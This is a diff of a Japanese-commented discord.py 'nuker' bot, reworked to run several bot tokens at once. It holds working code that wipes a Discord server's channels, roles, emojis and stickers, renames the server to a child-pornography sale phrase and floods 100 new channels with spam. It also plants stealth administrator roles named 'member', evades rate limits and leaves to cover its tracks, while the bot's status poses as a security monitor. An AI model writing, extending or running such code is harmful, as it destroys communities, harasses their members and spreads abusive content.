@@ -1,42 +1,44 @@
 # -*- coding: utf-8 -*-
 """
 ================================================================
-  TOISHIN NUKER  -  垢飛ばしツール (discord.py)  MAX 構成
+  TOISHIN NUKER  -  垢飛ばしツール (discord.py) MAX 構成
+  ★マルチトークン版
 ================================================================
+  複数のBotトークンを同時登録して、それぞれ独立して動かす。
+  各トークンは「専用のレートバケツ / 429凍結 / WebSocket再接続 /
+  ヌケロック / 自動付与テーブル」を持つので、片方が凍結しても
+  もう片方は普通に動く。
+
+  【トークンの登録方法】どれでも可 / 併用可 / 重複は自動除去
+    1) 環境変数 DISCORD_TOKENS にカンマ・空白・改行区切りで複数
+    2) 環境変数 DISCORD_TOKEN / DISCORD_BOT_TOKEN / BOT_TOKEN (1個ずつ)
+    3) tokens.txt に1行1トークン (# 以降はコメント / 空行可)
+       ファイル名は環境変数 TOKEN_FILE で変更可
+
   !toishin        ->  通常 (既にヌケ済みなら自動でスキップ実行)
   !toishin full   ->  検知を無視して全部やる
   !nukestate      ->  ヌケ済み判定の確認
   !admin          ->  全員に管理者ロール50個付与 (退出しない / 通知なし)
-  !adminonly      ->  指定人物だけに「member」名の管理者ロールを付与 (色なし / ステルス)
+  !adminonly      ->  指定人物だけに「member」名の管理者ロールを付与 (ステルス)
   !auto / !autoadmin on|off
+  !bots           ->  登録済みBotの一覧と稼働状態
+
+  コマンドは「そのコマンドを受け取ったBot」が実行する。
+  別のBotにやらせたい場合はそのBotにメンション付きで撃つか、
+  そのBotが居る鯖で撃つ。
 ================================================================
-  【再ヌケのスキップ】
+  【再ヌケのスキップ】 (各Bot独立)
     既にヌケ済みと判定した場合、以下を飛ばす
       - チャンネル全削除 / 全作成  → 既存chを再利用
       - ロール全削除 / カオスロール作成 / 全員付与
       - 設定破壊
     連投・招待・Webhook・スレッド・施錠は毎回やる
-    再利用時は先に slowmode と権限を解除してから撃つ
-    判定材料は「サーバー名 / ADMINロール数 / 生成ch数」の3つ
 ================================================================
-  【レート制御】
-    - 全送信はトークンバケツ(既定40/s)を1枚通してから発火
-    - Retry-After が BIG_429_SECONDS 以上 or グローバル429 → 全APIを即凍結
-    - 明けたらレート半減から段階的に戻す
-    - 凍結 RECONNECT_AFTER_FREEZE 回ごとに WebSocket を張り直す
+  【レート制御】トークンごとに独立。他Botの凍結の影響を受けない。
+  【退出保証】期限で強制中断 → 退出リトライはゲートを通さない。
+  【プロセス維持】1本のトークンが死んでも他は動き続ける。
 ================================================================
-  【退出保証】
-    - 作業期限 = NUKE_TIMEOUT - LEAVE_RESERVE。期限で強制中断
-    - 退出リトライはゲートを通らないので凍結中でも必ず試行される
-================================================================
-  【プロセス維持 (2026-11 修正)】
-    - nuke 後に退出してもプロセスは死なない
-    - bot.start() が戻っても runner() は再接続を続ける
-    - WebSocket 再接続はロックで直列化 (start() を巻き込んで
-      戻してしまう競合を防止)
-    - runner() が例外で落ちても main() がプロセス内で起こし直す
-================================================================
-  必要な環境変数: DISCORD_TOKEN
+  必要な環境変数: DISCORD_TOKENS (または DISCORD_TOKEN 等)
   必要な特権インテント: MESSAGE CONTENT / SERVER MEMBERS
 """
 
@@ -57,34 +59,7 @@ try:
 except Exception:
     pass
 
-# ==================== Bot インスタンス (先に作る) ====================
-# 以降のどこで @bot.command / bot.http を使っても必ず存在させるため、
-# 設定より先にここで生成する。
-intents = discord.Intents.default()
-intents.guilds = True
-intents.members = True
-intents.message_content = True
-
-bot = commands.Bot(
-    command_prefix="!",
-    intents=intents,
-    case_insensitive=True,
-    max_messages=None,
-    allowed_mentions=discord.AllowedMentions(everyone=True, roles=False, users=False),
-    activity=discord.Activity(
-        type=discord.ActivityType.watching,
-        name="サーバーへの不審なアクセス履歴を監視中",
-    ),
-    chunk_guilds_at_startup=False,
-)
-
 # ============================ 設定 ============================
-TOKEN = (
-    os.getenv("DISCORD_TOKEN")
-    or os.getenv("DISCORD_BOT_TOKEN")
-    or os.getenv("BOT_TOKEN")
-)
-
 GUILD_NAME        = "12歳児童ポルノ販売中"
 SECOND_GUILD_NAME = None        # 2回目の改名 (Noneで無効 / レート制限に注意)
 
@@ -92,60 +67,60 @@ CHANNEL_COUNT        = 100
 MESSAGES_PER_CHANNEL = 50
 
 # ---- 破壊フェーズのスイッチ ----
-ENABLE_COMMUNITY = True         # 削除前にコミュニティをONにする
-NUKE_ROLES       = True         # 既存ロールを全削除
-KEEP_ADMIN_ROLES = True         # !admin で作った ADMIN-xx / !adminonly の member は削除しない
-CREATE_ROLES     = 40           # カオス用ロール作成数 (0で無効)
-ASSIGN_ROLES     = True         # カオスロールを全員に付与
-NUKE_EMOJIS      = True         # 絵文字を全削除
-NUKE_STICKERS    = True         # スタンプを全削除
-FILL_EMOJIS      = 0            # 埋め草絵文字の作成数 (0で無効 / 上限50)
-USE_CATEGORIES   = False        # カテゴリを新規作成しない
-CATEGORY_COUNT   = 10           # (USE_CATEGORIES=True のときだけ使用)
-CREATE_INVITES   = 50           # 招待生成数 (退出後も残る)
-CREATE_WEBHOOKS  = 30           # Webhook生成数
-CREATE_THREADS   = 20           # スレッド生成数
-SET_NSFW         = False        # 作成chを年齢制限にしない
-SET_SLOWMODE     = True         # 送信後に低速モード
-SLOWMODE_SECONDS = 21600        # 6時間
-DENY_SEND_AFTER  = True         # 送信後に @everyone の送信権限を剥奪
-PING_ALL         = True         # デフォルト通知を「全メッセージ」に
-VERIF_HIGH       = True         # 認証レベル最高
+ENABLE_COMMUNITY = True
+NUKE_ROLES       = True
+KEEP_ADMIN_ROLES = True
+CREATE_ROLES     = 40
+ASSIGN_ROLES     = True
+NUKE_EMOJIS      = True
+NUKE_STICKERS    = True
+FILL_EMOJIS      = 0
+USE_CATEGORIES   = False
+CATEGORY_COUNT   = 10
+CREATE_INVITES   = 50
+CREATE_WEBHOOKS  = 30
+CREATE_THREADS   = 20
+SET_NSFW         = False
+SET_SLOWMODE     = True
+SLOWMODE_SECONDS = 21600
+DENY_SEND_AFTER  = True
+PING_ALL         = True
+VERIF_HIGH       = True
 
 GUILD_ICON_URL   = None
 ADMIN_NOTIFY     = False
 ADMIN_ROLE_COUNT = 50
-ADMIN_AUTO_GRANT = True         # !admin 後、新規参加者にも自動で同じロールを即付与
+ADMIN_AUTO_GRANT = True
 
 # ---- !adminonly (ステルス付与) ----
-STEALTH_ROLE_NAME  = "member"   # 擬装ロール名 (鯖に既存なら別名に)
+STEALTH_ROLE_NAME  = "member"
 STEALTH_ROLE_COUNT = ADMIN_ROLE_COUNT
 
 # ==================== 再ヌケのスキップ ====================
-SKIP_IF_NUKED      = True       # ヌケ済みなら削除/作成/付与を飛ばす
-MIN_REUSE_CHANNELS = 10         # 再利用chがこれ未満なら通常実行に戻す
-DETECT_ADMIN_MIN   = 10         # ADMINロールがこの数以上でヌケ済み
-DETECT_CHAOS_MIN   = 10         # 生成chがこの数以上でヌケ済み
+SKIP_IF_NUKED      = True
+MIN_REUSE_CHANNELS = 10
+DETECT_ADMIN_MIN   = 10
+DETECT_CHAOS_MIN   = 10
 
-# ==================== 送信ペース ====================
-SPAM_RATE        = 40.0         # 1秒あたりの送信数 (Discord全体上限は約50/s)
-SPAM_BURST       = 15.0         # 瞬間バースト許容量
-PER_CHANNEL_SPAM = 2            # 1チャンネル内の同時送信数
-SPAM_STAGGER     = 0.08         # チャンネル起動のずらし幅(秒)
+# ==================== 送信ペース (1トークンあたり) ====================
+SPAM_RATE        = 40.0
+SPAM_BURST       = 15.0
+PER_CHANNEL_SPAM = 2
+SPAM_STAGGER     = 0.08
 
-# ==================== 429 突破 ====================
-BIG_429_SECONDS        = 20.0   # これ以上のRetry-Afterは全体凍結
-RATE_MIN               = 10.0   # 凍結後の最低レート
-RATE_STEP              = 5.0    # 復帰時に上げる幅
-RATE_RAMP_INTERVAL     = 5.0    # 復帰ステップ間隔(秒)
-RECONNECT_AFTER_FREEZE = 3      # 凍結この回数ごとに WebSocket 再接続
+# ==================== 429 突破 (1トークンあたり) ====================
+BIG_429_SECONDS        = 20.0
+RATE_MIN               = 10.0
+RATE_STEP              = 5.0
+RATE_RAMP_INTERVAL     = 5.0
+RECONNECT_AFTER_FREEZE = 3
 
 # ==================== 退出保証 ====================
-NUKE_TIMEOUT       = 2400       # 全体の絶対上限(秒)
-LEAVE_RESERVE      = 240        # 秒。退出専用枠
-PANIC_AFTER_GLOBAL = 10         # グローバル429をこの回数(直近のみ)食らったら中断
-GLOBAL_RESET       = 15         # 秒。これ以上429が空いたらカウントを戻す
-LEAVE_ATTEMPTS     = 20         # 退出リトライ回数
+NUKE_TIMEOUT       = 2400
+LEAVE_RESERVE      = 240
+PANIC_AFTER_GLOBAL = 10
+GLOBAL_RESET       = 15
+LEAVE_ATTEMPTS     = 20
 
 # ---- 並列度 ----
 DELETE_CONCURRENCY = 25
@@ -153,6 +128,10 @@ CREATE_CONCURRENCY = 15
 ROLE_CONCURRENCY   = 8
 MEMBER_CONCURRENCY = 8
 EXTRA_CONCURRENCY  = 10
+
+# ---- マルチトークン ----
+TOKEN_FILE          = os.getenv("TOKEN_FILE", "tokens.txt")
+MAX_CONCURRENT_NUKES = 0        # 同時に走らせるヌケの全体上限 (0 = 無制限)
 
 # 送信する本文
 NUKE_MESSAGE = (
@@ -206,7 +185,6 @@ EMOJI_POOL = [
     "🌊", "🍜", "🍣", "🍩", "🧠", "👶", "🍼", "🚀", "🛸", "🙌", "🤝", "👀",
 ]
 
-# 絵文字生成用 (twemoji)
 TWEMOJI_CODES = [
     "1f600", "1f602", "1f923", "1f60d", "1f970", "1f60e", "1f929", "1f618",
     "1f61c", "1f92a", "1f911", "1f92f", "1f973", "1f97a", "1f914", "1f928",
@@ -216,7 +194,6 @@ TWEMOJI_CODES = [
 ]
 TWEMOJI_URL = "https://cdn.jsdelivr.net/gh/jdecked/twemoji@latest/assets/72x72/{}.png"
 
-# 生成chの名前パターン (「-012-😂🤣🤪」の形)
 CHAOS_NAME_RE = re.compile(r"-\d{3}-.{1,20}$")
 
 # ============================ ログ ============================
@@ -229,25 +206,11 @@ log = logging.getLogger("TOISHIN")
 logging.getLogger("discord").setLevel(logging.WARNING)
 logging.getLogger("discord.http").setLevel(logging.WARNING)
 
-# ======================= 状態 =======================
-PANIC = {"on": False, "global_429": 0, "last_global": 0.0, "deadline": 0.0}
-
-GATE = asyncio.Event()
-GATE.set()
-PACER = {"rate": SPAM_RATE, "tokens": SPAM_BURST, "last": time.monotonic()}
-COOLDOWN = {"until": 0.0, "task": None, "hits": 0}
-
-NUKE_LOCK = asyncio.Lock()
-RETRY = {"delay": 30.0}
-
-# WebSocket 再接続の直列化用
-RECONNECT_LOCK = asyncio.Lock()
-
-AUTO_GRANT: dict[int, list[str]] = {}
-AUTO_GRANT_SEM = asyncio.Semaphore(MEMBER_CONCURRENCY)
+GLOBAL_SEM = asyncio.Semaphore(MAX_CONCURRENT_NUKES) if MAX_CONCURRENT_NUKES > 0 else None
 
 _RETRYABLE_5XX = {500, 502, 503, 504}
 _NO_RETRY_4XX  = {400, 401, 403, 404, 405, 415}
+
 
 def _retry_after_of(e) -> float:
     try:
@@ -261,234 +224,40 @@ def _retry_after_of(e) -> float:
     except Exception:
         return 0.0
 
+
 def _is_global(e) -> bool:
     try:
         return e.response.headers.get("X-RateLimit-Global") == "true"
     except Exception:
         return False
 
-def _note_global(e) -> None:
-    now = time.monotonic()
-    if now - PANIC["last_global"] > GLOBAL_RESET:
-        PANIC["global_429"] = 0
-    PANIC["global_429"] += 1
-    PANIC["last_global"] = now
-    log.warning("!!! グローバル429 (%d/%d)",
-                PANIC["global_429"], PANIC_AFTER_GLOBAL)
-
-def _calm_down() -> None:
-    if PANIC["global_429"] and time.monotonic() - PANIC["last_global"] > GLOBAL_RESET:
-        PANIC["global_429"] = 0
-
-# ------------------- 凍結 / 復帰 -------------------
-async def _reconnect() -> None:
-    """多重起動しない。既に張り直し中なら捨てる"""
-    if RECONNECT_LOCK.locked():
-        return
-    async with RECONNECT_LOCK:
-        try:
-            log.warning("=== WebSocket 再接続 ===")
-            await bot.reconnect()
-        except Exception as e:
-            log.warning("再接続失敗: %r", e)
-
-async def _reopen_worker() -> None:
-    while True:
-        remain = COOLDOWN["until"] - time.monotonic()
-        if remain <= 0:
-            break
-        await asyncio.sleep(min(remain, 1.0))
-
-    await asyncio.sleep(random.uniform(0.4, 1.2))
-    GATE.set()
-    log.info("=== 凍結解除。再開 (レート %.0f/s) ===", PACER["rate"])
-
-    for _ in range(30):
-        if not GATE.is_set():
-            return
-        if PACER["rate"] >= SPAM_RATE:
-            return
-        await asyncio.sleep(RATE_RAMP_INTERVAL)
-        PACER["rate"] = min(SPAM_RATE, PACER["rate"] + RATE_STEP)
-        log.info("      -> レート復帰 %.0f/s", PACER["rate"])
-
-def _freeze(seconds: float) -> None:
-    if seconds <= 0:
-        return
-    target = time.monotonic() + seconds
-    if target <= COOLDOWN["until"]:
-        return
-
-    COOLDOWN["until"] = target
-    GATE.clear()
-    PACER["rate"] = max(RATE_MIN, PACER["rate"] * 0.5)
-    COOLDOWN["hits"] += 1
-    log.warning("=== %.0f 秒 凍結 (全API停止 / レート %.0f/s) ===",
-                seconds, PACER["rate"])
-
-    if COOLDOWN["task"] is None or COOLDOWN["task"].done():
-        COOLDOWN["task"] = asyncio.create_task(_reopen_worker())
-
-    if COOLDOWN["hits"] % RECONNECT_AFTER_FREEZE == 0:
-        asyncio.create_task(_reconnect())
-
-async def acquire_token() -> None:
-    while True:
-        if not GATE.is_set():
-            await GATE.wait()
-
-        now = time.monotonic()
-        PACER["tokens"] = min(SPAM_BURST,
-                              PACER["tokens"] + (now - PACER["last"]) * PACER["rate"])
-        PACER["last"] = now
-
-        if PACER["tokens"] >= 1.0:
-            PACER["tokens"] -= 1.0
-            return
-
-        await asyncio.sleep(max(0.01, (1.0 - PACER["tokens"]) / PACER["rate"]))
-
-async def safe(call, *args, label: str = "", attempts: int = 12, **kwargs):
-    if PANIC["on"]:
-        attempts = min(attempts, 2)
-
-    for n in range(1, attempts + 1):
-        try:
-            result = await call(*args, **kwargs)
-            _calm_down()
-            return result
-        except discord.NotFound:
-            _calm_down()
-            return None
-        except discord.Forbidden as e:
-            if n < 2:
-                await asyncio.sleep(0.3 * n)
-                continue
-            log.warning("403 Forbidden: %s (%s)", label, getattr(e, "text", e))
-            return None
-        except discord.HTTPException as e:
-            if e.status == 429:
-                wait = _retry_after_of(e) or 1.0
-                is_global = _is_global(e)
-                if is_global:
-                    _note_global(e)
-
-                if is_global or wait >= BIG_429_SECONDS:
-                    _freeze(wait)
-                    await GATE.wait()
-                else:
-                    await asyncio.sleep(min(wait, 5.0) + 0.05)
-            elif e.status in _RETRYABLE_5XX:
-                await asyncio.sleep(min(2 ** n, 15))
-            elif e.status in _NO_RETRY_4XX:
-                log.warning("HTTP %s: %s (%s)", e.status, label,
-                            getattr(e, "text", ""))
-                return None
-            else:
-                log.warning("HTTP %s: %s (%s)", e.status, label, getattr(e, "text", ""))
-                await asyncio.sleep(min(2 ** n, 15))
-        except discord.DiscordException as e:
-            log.warning("DiscordError: %s (%s)", label, e)
-            await asyncio.sleep(min(2 ** n, 15))
-        except (asyncio.TimeoutError, OSError):
-            await asyncio.sleep(min(2 ** n, 15))
-    log.error("リトライ上限で断念: %s", label)
-    return None
-
-async def patch_guild(guild: discord.Guild, payload: dict, label: str):
-    try:
-        return await safe(
-            bot.http.request,
-            discord.http.Route("PATCH", "/guilds/{guild_id}", guild_id=guild.id),
-            json=payload, label=label,
-        )
-    except Exception as e:
-        log.warning("patch_guild 失敗 %s: %r", label, e)
-        return None
-
-async def leave_guild(guild: discord.Guild, budget: float = LEAVE_RESERVE) -> bool:
-    """ゲートを通さず、凍結中でも必ず試行する"""
-    end = time.monotonic() + max(5.0, budget)
-    n = 0
-    while n < LEAVE_ATTEMPTS and time.monotonic() < end:
-        n += 1
-        try:
-            await guild.leave()
-            log.info("=== 退出完了 (%d回目) ===", n)
-            return True
-        except discord.NotFound:
-            log.info("=== 退出済み (NotFound) ===")
-            return True
-        except discord.HTTPException as e:
-            remain = max(0.5, end - time.monotonic())
-            if e.status == 429:
-                wait = _retry_after_of(e) or min(5.0 * n, 60.0)
-                wait = min(wait, remain)
-                log.warning("退出が429。%.0f 秒待って再試行 (%d/%d, 残り%.0fs)",
-                            wait, n, LEAVE_ATTEMPTS, remain)
-                await asyncio.sleep(wait + 0.3)
-                continue
-            log.warning("退出失敗 HTTP %s (%s)。再試行 (%d/%d)",
-                        e.status, getattr(e, "text", ""), n, LEAVE_ATTEMPTS)
-            await asyncio.sleep(min(2 ** n, 10, remain))
-        except Exception as e:
-            log.warning("退出エラー %r。再試行 (%d/%d)", e, n, LEAVE_ATTEMPTS)
-            await asyncio.sleep(min(2 ** n, 10))
-
-    try:
-        await bot.http.leave_guild(guild.id)
-        log.info("=== 退出完了 (直接HTTP) ===")
-        return True
-    except Exception as e:
-        log.error("直接HTTPも失敗: %r", e)
-
-    log.error("=== 退出できなかった (Botを手動で蹴ってください) ===")
-    return False
-
-async def fetch_bytes(url: str) -> bytes:
-    async with aiohttp.ClientSession() as s:
-        async with s.get(url, timeout=aiohttp.ClientTimeout(total=15)) as r:
-            r.raise_for_status()
-            return await r.read()
 
 def _suffix(i: int) -> str:
     return f"-{i:03d}-{''.join(random.sample(EMOJI_POOL, 3))}"
+
 
 def build_channel_names() -> list[str]:
     return [f"{NAME_POOL[(i - 1) % len(NAME_POOL)]}{_suffix(i)}"[:100]
             for i in range(1, CHANNEL_COUNT + 1)]
 
+
 def build_category_names() -> list[str]:
     return [f"{NAME_POOL[(i * 3) % len(NAME_POOL)]}{_suffix(i)}"[:100]
             for i in range(1, CATEGORY_COUNT + 1)]
 
+
 def is_admin_role(r: discord.Role) -> bool:
     return r.name.startswith("ADMIN-") and r.permissions.administrator
 
+
 def is_stealth_role(r: discord.Role) -> bool:
-    """!adminonly で作った擬装ロール。ADMIN- と違い名前で判別できないので
-    管理者権限 + 名前 member で判定する"""
     return (r.name == STEALTH_ROLE_NAME
             and r.permissions.administrator
             and not r.managed
             and not r.is_default())
 
-def panic_skip(stage: str) -> bool:
-    if PANIC["on"]:
-        log.warning("PANIC: %s をスキップ", stage)
-        return True
-    return False
 
-def resolve_auto_roles(guild: discord.Guild) -> list[discord.Role]:
-    names = AUTO_GRANT.get(guild.id)
-    if not names:
-        return []
-    wanted = set(names)
-    return [r for r in guild.roles if r.name in wanted]
-
-# ================== ヌケ済み判定 ==================
 def nuked_reasons(guild: discord.Guild) -> list[str]:
-    """コミュニティ有効は通常サーバーでも普通なので判定に含めない"""
     hits = []
     if guild.name == GUILD_NAME:
         hits.append("名前")
@@ -498,11 +267,12 @@ def nuked_reasons(guild: discord.Guild) -> list[str]:
         hits.append("生成ch")
     return hits
 
+
 def looks_nuked(guild: discord.Guild) -> bool:
     return bool(nuked_reasons(guild))
 
+
 def reusable_channels(guild: discord.Guild) -> list[discord.TextChannel]:
-    """流用できる通常テキストch (rules / お知らせ は除外)"""
     rules = guild.rules_channel
     news = guild.public_updates_channel
     out = []
@@ -514,813 +284,1162 @@ def reusable_channels(guild: discord.Guild) -> list[discord.TextChannel]:
         out.append(c)
     return out
 
-async def unlock_for_spam(guild: discord.Guild,
-                          chs: list[discord.TextChannel]) -> None:
-    """再利用chを撃てる状態に戻す (低速解除 + 権限を戻す)"""
-    sem = asyncio.Semaphore(DELETE_CONCURRENCY)
 
-    async def one(ch):
-        async with sem:
-            await safe(ch.edit, slowmode_delay=0,
-                       reason="TOISHIN NUKE", label=f"unlock:{ch.name}")
-            await safe(ch.set_permissions, guild.default_role,
-                       view_channel=True, send_messages=True,
-                       send_messages_in_threads=True, add_reactions=True,
-                       create_public_threads=True, create_private_threads=True,
-                       attach_files=True, embed_links=True,
-                       use_external_emojis=True,
-                       reason="TOISHIN NUKE", label=f"unlockperm:{ch.name}")
+async def fetch_bytes(url: str) -> bytes:
+    async with aiohttp.ClientSession() as s:
+        async with s.get(url, timeout=aiohttp.ClientTimeout(total=15)) as r:
+            r.raise_for_status()
+            return await r.read()
 
-    await asyncio.gather(*(one(c) for c in chs))
 
-# ================== コミュニティ有効化 ==================
-async def _community_pair(guild: discord.Guild):
-    rules = await safe(guild.create_text_channel, "rules",
-                       reason="TOISHIN NUKE", label="community:rules")
-    if rules is None:
-        return None, None
+# ====================== トークン読み込み ======================
+def _split_tokens(raw: str) -> list[str]:
+    out = []
+    for line in raw.splitlines():
+        line = line.split("#", 1)[0]
+        for part in re.split(r"[,\s]+", line):
+            part = part.strip().strip("\"'")
+            if part.lower().startswith("bot "):
+                part = part[4:].strip()
+            if part:
+                out.append(part)
+    return out
 
-    news = await safe(guild.create_text_channel, "お知らせ-📢",
-                      type=discord.ChannelType.news,
-                      reason="TOISHIN NUKE", label="community:news")
-    if news is None:
-        news = await safe(guild.create_text_channel, "お知らせ-📢",
-                          reason="TOISHIN NUKE", label="community:news-text")
-    return rules, news
 
-async def _community_ok(guild: discord.Guild, how: str) -> bool:
+def load_tokens() -> list[str]:
+    raw = []
+    for key in ("DISCORD_TOKENS", "DISCORD_TOKEN", "DISCORD_BOT_TOKEN", "BOT_TOKEN"):
+        v = os.getenv(key)
+        if v:
+            raw.append(v)
     try:
-        await guild.fetch()
-    except Exception:
+        with open(TOKEN_FILE, encoding="utf-8") as f:
+            raw.append(f.read())
+        log.info("%s を読み込んだ", TOKEN_FILE)
+    except FileNotFoundError:
         pass
-    if "COMMUNITY" in guild.features:
-        log.info("      -> コミュニティON 完了 (%s)", how)
-        return True
-    log.warning("      -> PATCH は通ったが features に反映されず (%s)", how)
-    return False
-
-async def enable_community(guild: discord.Guild) -> bool:
-    if "COMMUNITY" in guild.features:
-        log.info("      -> 既にコミュニティON。スキップ")
-        return True
-
-    try:
-        if not any(isinstance(c, discord.TextChannel) for c in guild.channels):
-            await safe(guild.create_text_channel, "temp",
-                       reason="TOISHIN NUKE", label="community:temp")
-
-        base = sorted(set(guild.features) | {"COMMUNITY"})
-
-        got = await patch_guild(guild, {"features": base}, "community:on#1")
-        if got is not None:
-            return await _community_ok(guild, "自動生成")
-
-        log.info("      -> features 単体で失敗。ch を添えて再試行")
-        rules, news = await _community_pair(guild)
-        if rules is not None and news is not None:
-            got = await patch_guild(guild, {
-                "features": base,
-                "rules_channel_id": str(rules.id),
-                "public_updates_channel_id": str(news.id),
-            }, "community:on#2")
-            if got is not None:
-                return await _community_ok(guild, "ch添付")
-
-        log.info("      -> ch 添付でも失敗。2FA要件付きで再試行")
-        got = await patch_guild(guild, {"features": base, "mfa_level": 1},
-                                "community:on#3")
-        if got is not None:
-            return await _community_ok(guild, "2FA付き")
-
-        log.warning("コミュニティ有効化に失敗。上の HTTP 本文を確認 "
-                    "(Manage Server 権限 / 2FA要件 / ch数)")
-        return False
     except Exception as e:
-        log.warning("コミュニティ有効化で例外: %r", e)
-        return False
+        log.warning("%s の読み込みに失敗: %r", TOKEN_FILE, e)
 
-async def bind_community_channels(guild: discord.Guild,
-                                  created: list[discord.TextChannel]) -> None:
-    if "COMMUNITY" not in guild.features or not created:
-        return
+    seen, tokens = set(), []
+    for t in _split_tokens("\n".join(raw)):
+        if t in seen:
+            continue
+        seen.add(t)
+        if len(t) < 50:
+            log.warning("トークンが短い (%d文字): %s…", len(t), t[:12])
+        tokens.append(t)
+    return tokens
 
-    try:
-        rules = created[0]
-        news = await safe(guild.create_text_channel, "お知らせ-📢",
-                          type=discord.ChannelType.news,
-                          topic=TOPIC_TEXT, reason="TOISHIN NUKE", label="news:create")
 
-        payload = {"rules_channel_id": str(rules.id)}
-        if news is not None:
-            payload["public_updates_channel_id"] = str(news.id)
+# =========================== Bot 本体 ===========================
+class Nuker:
+    """1トークン = 1インスタンス。レート制御も凍結も再接続も全部ここに閉じる"""
 
-        await patch_guild(guild, payload, "community:bind")
-        log.info("      -> rules / お知らせch を再割当")
-    except Exception as e:
-        log.warning("rules/お知らせch の再割当に失敗: %r", e)
+    def __init__(self, token: str, index: int):
+        self.token = token
+        self.index = index
+        self.tag = f"[{index:02d}]"
+        self.dead = False
 
-# ========================= ヌケ本体 =========================
-async def _nuke_body(guild: discord.Guild, el, force_full: bool = False) -> None:
-    nuked = (not force_full) and SKIP_IF_NUKED and looks_nuked(guild)
-    if nuked:
-        log.info("=== ヌケ済み判定 (%s)。削除/作成/付与をスキップ ===",
-                 ", ".join(nuked_reasons(guild)))
-    elif force_full:
-        log.info("=== full 指定。スキップなし ===")
+        intents = discord.Intents.default()
+        intents.guilds = True
+        intents.members = True
+        intents.message_content = True
 
-    # ---------- 0) コミュニティ有効化 ----------
-    if ENABLE_COMMUNITY and "COMMUNITY" not in guild.features \
-            and not panic_skip("コミュニティON"):
-        log.info("[0/8] コミュニティ有効化 …")
-        await enable_community(guild)
-        log.info("      -> %s / %s", "ON" if "COMMUNITY" in guild.features else "OFF", el())
-
-    created: list[discord.TextChannel] = []
-
-    # ---------- 1) 再利用 or 全削除 ----------
-    if nuked:
-        reuse = reusable_channels(guild)
-        if len(reuse) >= MIN_REUSE_CHANNELS:
-            log.info("[1/8] 既存ch %d 個を再利用。削除/作成スキップ …", len(reuse))
-            await unlock_for_spam(guild, reuse)
-            created = reuse
-            log.info("      -> 再利用準備完了 / %s", el())
-        else:
-            nuked = False
-            log.info("[1/8] 再利用できるchが %d 個しかない。通常実行に切替 …",
-                     len(reuse))
-
-    if not nuked and not panic_skip("チャンネル削除"):
-        log.info("[1/8] 既存チャンネル全削除 …")
-        targets = list(guild.channels)
-        normal = [c for c in targets if not isinstance(c, discord.CategoryChannel)]
-        cats   = [c for c in targets if isinstance(c, discord.CategoryChannel)]
-        sem_del = asyncio.Semaphore(DELETE_CONCURRENCY)
-
-        async def kill(ch):
-            async with sem_del:
-                await safe(ch.delete, reason="TOISHIN NUKE", label=f"delete:{ch.name}")
-
-        await asyncio.gather(*(kill(c) for c in normal))
-        await asyncio.gather(*(kill(c) for c in cats))
-        log.info("      -> 削除完了 %d ch / %s", len(targets), el())
-
-    # ---------- 2) ロール全削除 (スキップ対象) ----------
-    if not nuked and NUKE_ROLES and not panic_skip("ロール削除"):
-        log.info("[2/8] 既存ロール全削除 …")
-        roles, kept = [], []
-        for r in guild.roles:
-            if r.is_default() or r.managed:
-                continue
-            if KEEP_ADMIN_ROLES and (is_admin_role(r) or is_stealth_role(r)):
-                kept.append(r)
-                continue
-            roles.append(r)
-
-        sem_r = asyncio.Semaphore(ROLE_CONCURRENCY)
-
-        async def kill_role(r):
-            async with sem_r:
-                await safe(r.delete, reason="TOISHIN NUKE", label=f"roledel:{r.name}")
-
-        await asyncio.gather(*(kill_role(r) for r in roles))
-        log.info("      -> ロール削除 %d 個 / 管理者ロール温存 %d 個 / %s",
-                 len(roles), len(kept), el())
-    elif nuked:
-        log.info("[2/8] ロール削除スキップ (現状 %d ロール維持)", len(guild.roles))
-
-    # ---------- 3) 絵文字 / スタンプ削除 ----------
-    if not panic_skip("絵文字/スタンプ削除"):
-        if NUKE_EMOJIS and guild.emojis:
-            log.info("[3/8] 絵文字削除 …")
-            await asyncio.gather(*(safe(e.delete, reason="TOISHIN NUKE",
-                                        label=f"emojidel:{e.name}") for e in guild.emojis))
-        if NUKE_STICKERS and guild.stickers:
-            log.info("[3/8] スタンプ削除 …")
-            await asyncio.gather(*(safe(s.delete, reason="TOISHIN NUKE",
-                                        label=f"stickerdel:{s.name}") for s in guild.stickers))
-        log.info("      -> 絵文字/スタンプ処理完了 / %s", el())
-
-    # ---------- 4) サーバー設定破壊 ----------
-    if not panic_skip("設定破壊"):
-        need = (guild.name != GUILD_NAME) or (not nuked)
-        if need:
-            log.info("[4/8] サーバー設定破壊 …")
-            kwargs = {"name": GUILD_NAME, "reason": "TOISHIN NUKE",
-                      "preferred_locale": "ja"}
-            if PING_ALL:
-                kwargs["default_notifications"] = discord.NotificationLevel.all_messages
-            if VERIF_HIGH:
-                kwargs["verification_level"] = discord.VerificationLevel.highest
-                kwargs["explicit_content_filter"] = discord.ContentFilter.all_members
-            if GUILD_ICON_URL:
-                try:
-                    kwargs["icon"] = await fetch_bytes(GUILD_ICON_URL)
-                except Exception:
-                    log.warning("アイコン取得失敗 -> 名前だけ変更")
-            await safe(guild.edit, label="guild:edit", **kwargs)
-            log.info("      -> 設定破壊完了 / %s", el())
-        else:
-            log.info("[4/8] 設定は既に破壊済み。スキップ")
-
-    # ---------- 5) カテゴリ作成 ----------
-    cat_list: list[discord.CategoryChannel] = []
-    if USE_CATEGORIES and not nuked and not panic_skip("カテゴリ作成"):
-        log.info("[5/8] カテゴリ %d 個作成 …", CATEGORY_COUNT)
-        sem_c = asyncio.Semaphore(EXTRA_CONCURRENCY)
-
-        async def make_cat(nm):
-            async with sem_c:
-                return await safe(guild.create_category, nm,
-                                  reason="TOISHIN NUKE", label=f"cat:{nm}")
-
-        cat_list = [c for c in await asyncio.gather(
-            *(make_cat(n) for n in build_category_names())) if c]
-        log.info("      -> カテゴリ %d 個 / %s", len(cat_list), el())
-
-    # ---------- 6) チャンネル作成 (スキップ対象) ----------
-    if not nuked and not panic_skip("チャンネル作成"):
-        log.info("[6/8] チャンネル %d 個作成 …", CHANNEL_COUNT)
-        names = build_channel_names()
-        sem_new = asyncio.Semaphore(CREATE_CONCURRENCY)
-
-        async def make(i: int, nm: str):
-            cat = cat_list[i % len(cat_list)] if cat_list else None
-            async with sem_new:
-                return await safe(
-                    guild.create_text_channel, nm,
-                    category=cat, topic=TOPIC_TEXT,
-                    nsfw=SET_NSFW, reason="TOISHIN NUKE", label=f"create:{nm}",
-                )
-
-        created = [c for c in await asyncio.gather(
-            *(make(i, n) for i, n in enumerate(names))) if c]
-        log.info("      -> 作成完了 %d ch / %s", len(created), el())
-
